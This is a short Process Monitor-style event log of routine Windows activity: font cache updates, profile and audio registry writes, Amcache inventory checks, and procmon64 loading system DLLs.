+7:09:25,File,CreateFile,svchost.exe,1916,C:\Windows\ServiceProfiles\LocalService\AppData\Local\FontCache\~FontCache-FontSet-S-1-5-18.dat,N/A
+7:09:27,Registry,RegSetValue,svchost.exe,1348,HKLM\SOFTWARE\Microsoft\Windows NT\CurrentVersion\ProfileService\References\S-1-5-21-747391862-3244794023-231862274-1000\RefCount,  =  04 00 00 00
+7:09:27,File,CreateFolder,svchost.exe,1348,C:\Users\besto\AppData\Roaming\Microsoft\Windows
+7:09:27,Registry,RegSetValue,svchost.exe,1348,HKLM\SOFTWARE\Microsoft\Windows NT\CurrentVersion\ProfileService\References\S-1-5-21-747391862-3244794023-231862274-1000\RefCount,  =  03 00 00 00
+7:09:27,File,CreateFile,svchost.exe,1916,C:\Windows\ServiceProfiles\LocalService\AppData\Local\FontCache,N/A
+7:09:27,File,RenameFile,svchost.exe,1916,C:\Windows\ServiceProfiles\LocalService\AppData\Local\FontCache\~FontCache-FontSet-S-1-5-18.dat,C:\Windows\ServiceProfiles\LocalService\AppData\Local\FontCache\FontCache-FontSet-S-1-5-18.dat
+7:09:27,File,CreateFile,svchost.exe,1916,C:\Windows\ServiceProfiles\LocalService\AppData\Local\FontCache,N/A
+7:09:27,File,RenameFile,svchost.exe,1916,C:\Windows\ServiceProfiles\LocalService\AppData\Local\FontCache\~FontCache-S-1-5-18.dat,C:\Windows\ServiceProfiles\LocalService\AppData\Local\FontCache\FontCache-S-1-5-18.dat
+7:09:27,Registry,RegSetValue,svchost.exe,2060,HKCU\SOFTWARE\Microsoft\Internet Explorer\LowRegistry\Audio\PolicyConfig\PropertyStore\334f558c_0\{219ED5A0-9CBF-4F3A-B927-37C9E5C5F14F}\5,  =  0B 00 00 00 00 00 00 00 00 00 00 00 00 00 00 00
+7:09:27,Registry,RegSetValue,svchost.exe,2060,HKCU\SOFTWARE\Microsoft\Internet Explorer\LowRegistry\Audio\PolicyConfig\PropertyStore\334f558c_0\{219ED5A0-9CBF-4F3A-B927-37C9E5C5F14F}\4,  =  04 20 00 00 00 00 00 00 18 00 00 00 00 00 00 00
+7:09:27,Registry,RegSetValue,svchost.exe,2060,HKCU\SOFTWARE\Microsoft\Internet Explorer\LowRegistry\Audio\PolicyConfig\PropertyStore\334f558c_0\{219ED5A0-9CBF-4F3A-B927-37C9E5C5F14F}\3,  =  04 00 00 00 00 00 00 00 00 00 80 3F 00 00 00 00
+7:09:27,Registry,RegSetValue,svchost.exe,1348,HKLM\SOFTWARE\Microsoft\Windows NT\CurrentVersion\ProfileService\References\S-1-5-21-747391862-3244794023-231862274-1000\RefCount,  =  04 00 00 00
+7:09:27,File,CreateFolder,svchost.exe,1348,C:\Users\besto\AppData\Roaming\Microsoft\Windows
+7:09:27,Registry,RegSetValue,svchost.exe,2060,HKCU\SOFTWARE\Microsoft\Internet Explorer\LowRegistry\Audio\PolicyConfig\PropertyStore\334f558c_0\{219ED5A0-9CBF-4F3A-B927-37C9E5C5F14F}\5,  =  0B 00 00 00 00 00 00 00 00 00 00 00 00 00 00 00
+7:09:27,Registry,RegSetValue,svchost.exe,2060,HKCU\SOFTWARE\Microsoft\Internet Explorer\LowRegistry\Audio\PolicyConfig\PropertyStore\334f558c_0\{219ED5A0-9CBF-4F3A-B927-37C9E5C5F14F}\4,  =  04 20 00 00 00 00 00 00 18 00 00 00 00 00 00 00
+7:09:27,Registry,RegSetValue,svchost.exe,2060,HKCU\SOFTWARE\Microsoft\Internet Explorer\LowRegistry\Audio\PolicyConfig\PropertyStore\334f558c_0\{219ED5A0-9CBF-4F3A-B927-37C9E5C5F14F}\3,  =  04 00 00 00 00 00 00 00 00 00 80 3F 00 00 00 00
+7:09:27,File,CreateFile,svchost.exe,7080,C:\Windows\appcompat\Programs\Amcache.hve,N/A
+7:09:27,File,CreateFile,svchost.exe,7080,C:\Windows\appcompat\Programs\Amcache.hve,N/A
+7:09:27,Registry,RegSetValue,svchost.exe,7080,\REGISTRY\A\{2c0db136-d325-6766-d691-9dbe0fbc0224}\Root\InventoryApplicationFile\WritePermissionsCheck,  =  1
+7:09:27,Registry,RegDeleteKey,svchost.exe,7080,\REGISTRY\A\{2c0db136-d325-6766-d691-9dbe0fbc0224}\Root\InventoryApplicationFile\PermissionsCheckTestKey
+7:09:27,File,CreateFile,procmon64.exe,7784,C:\Users\besto\AppData\Local\Temp\procmon64.exe,N/A
+7:09:27,File,CreateFile,procmon64.exe,7784,C:\Windows\System32\ntdll.dll,ffc0099cc499abf355130f6334313504,,
+7:09:27,File,CreateFile,procmon64.exe,7784,C:\Windows\System32\kernel32.dll,f7110f4e43af6da3f8313467bf27b336,,
+7:09:27,File,CreateFile,procmon64.exe,7784,C:\Windows\System32\KernelBase.dll,28d93a964448e1a2b9ad5fe42261ceff,,
